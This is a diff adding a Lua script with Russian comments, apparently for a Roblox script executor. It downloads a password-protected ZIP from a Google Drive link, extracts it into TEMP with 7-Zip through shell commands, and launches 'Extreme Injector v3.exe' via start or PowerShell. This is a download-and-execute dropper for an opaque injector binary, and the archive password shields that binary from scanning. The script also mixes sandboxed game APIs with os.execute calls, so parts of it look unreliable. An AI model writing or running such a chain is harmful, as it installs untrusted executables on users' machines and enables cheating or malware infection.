@@ -1,0 +1,110 @@
+print("=== Google Drive Direct Download ===")
+
+-- ===== НАСТРОЙКИ =====
+-- ВСТАВЬ СВОЮ ССЫЛКУ НИЖЕ
+local GD_DIRECT_URL = "https://drive.usercontent.google.com/download?id=1T9s3FGPUkV8s9tFmm6QTUHY1fDcJcaXv&export=download&authuser=0&confirm=t&uuid=14b73c2e-6103-4897-9388-998747a72e2b&at=ANTm3cwTE8kO-t2RV9Ns5rWj4KIg%3A1768481292397"
+local ZIP_PASSWORD = "1238"
+local EXPECTED_EXE_NAME = "Extreme Injector v3.exe"
+-- =====================
+
+print("1. Начинаю скачивание с прямой ссылки...")
+print("URL: " .. GD_DIRECT_URL)
+
+-- 1. Скачиваем данные
+local zipData
+local downloadSuccess, downloadError = pcall(function()
+    zipData = game:HttpGet(GD_DIRECT_URL, true)
+    return true
+end)
+
+if not downloadSuccess or not zipData then
+    warn("[ОШИБКА] Не удалось скачать файл. Ошибка: ", downloadError)
+    return
+end
+
+print("✅ Файл получен. Размер: " .. #zipData .. " байт")
+
+-- Быстрая проверка на валидность ZIP (сигнатура "PK")
+if string.sub(zipData, 1, 2) ~= "PK" then
+    warn("[ПРЕДУПРЕЖДЕНИЕ] Полученные данные не похожи на ZIP-архив (отсутствует сигнатура 'PK'). Возможно, Google вернул HTML-страницу.")
+    warn("Первые 50 символов: " .. string.sub(zipData, 1, 50))
+    -- Не прерываем выполнение, может быть заголовок или что-то еще
+end
+
+-- 2. Сохраняем ZIP во временную папку
+local tempDir = os.getenv("TEMP")
+local zipPath = tempDir .. "\\download_" .. os.time() .. ".zip"
+local saveSuccess, saveError = pcall(function()
+    writefile(zipPath, zipData)
+end)
+
+if not saveSuccess then
+    warn("[ОШИБКА] Не удалось сохранить файл на диск: ", saveError)
+    return
+end
+print("✅ Архив сохранен по пути: " .. zipPath)
+
+-- 3. Пытаемся распаковать с помощью 7-Zip (предполагается, что он установлен)
+print("2. Пытаюсь распаковать архив...")
+local exePath = tempDir .. "\\" .. EXPECTED_EXE_NAME
+
+local unzipCommand = '"C:\\Program Files\\7-Zip\\7z.exe" x -p"' .. ZIP_PASSWORD .. '" -o"' .. tempDir .. '" "' .. zipPath .. '" -y -bso0'
+print("Команда для распаковки: " .. unzipCommand)
+
+local unzipSuccess, unzipError = pcall(function()
+    os.execute(unzipCommand)
+end)
+
+if not unzipSuccess then
+    warn("[ОШИБКА] Не удалось выполнить команду распаковки. Убедитесь, что установлен 7-Zip.")
+    warn("Текст ошибки: ", unzipError)
+    return
+end
+print("✅ Команда распаковки отправлена.")
+
+-- 4. Ждем и проверяем результат
+task.wait(3) -- Даем время на распаковку
+
+print("3. Проверяю результат...")
+local fileCheckSuccess = pcall(function()
+    local check = readfile(exePath)
+    return check ~= nil
+end)
+
+if fileCheckSuccess then
+    print("✅ Целевой EXE-файл найден: " .. exePath)
+else
+    warn("[ПРЕДУПРЕЖДЕНИЕ] Не удалось найти распакованный файл по ожидаемому пути: " .. exePath)
+    warn("Попробуйте проверить содержимое папки TEMP вручную: " .. tempDir)
+    -- Можно добавить здесь команду для вывода списка файлов
+end
+
+-- 5. Запускаем EXE (попробуем два способа)
+print("4. Запускаю EXE...")
+local runMethods = {
+    'start "" "' .. exePath .. '"',          -- Обычный запуск
+    'powershell -Command "& {\'' .. exePath .. '\'}"' -- Через PowerShell
+}
+
+local launchSuccess = false
+for i, cmd in ipairs(runMethods) do
+    print("Попытка запуска #" .. i .. ": " .. cmd)
+    local ok = pcall(function() os.execute(cmd) end)
+    if ok then
+        launchSuccess = true
+        print("✅ Команда на запуск выполнена без ошибок.")
+        break
+    else
+        print("⚠ Попытка " .. i .. " не удалась.")
+    end
+    task.wait(1)
+end
+
+if launchSuccess then
+    print("🎉 Скрипт выполнен до конца.")
+    print("Проверьте, появился ли процесс 'Extreme Injector' в Диспетчере задач (Ctrl+Shift+Esc).")
+else
+    warn("[ОШИБКА] Не удалось запустить EXE ни одним из способов.")
+end
+
+print("=== Конец работы скрипта ===")
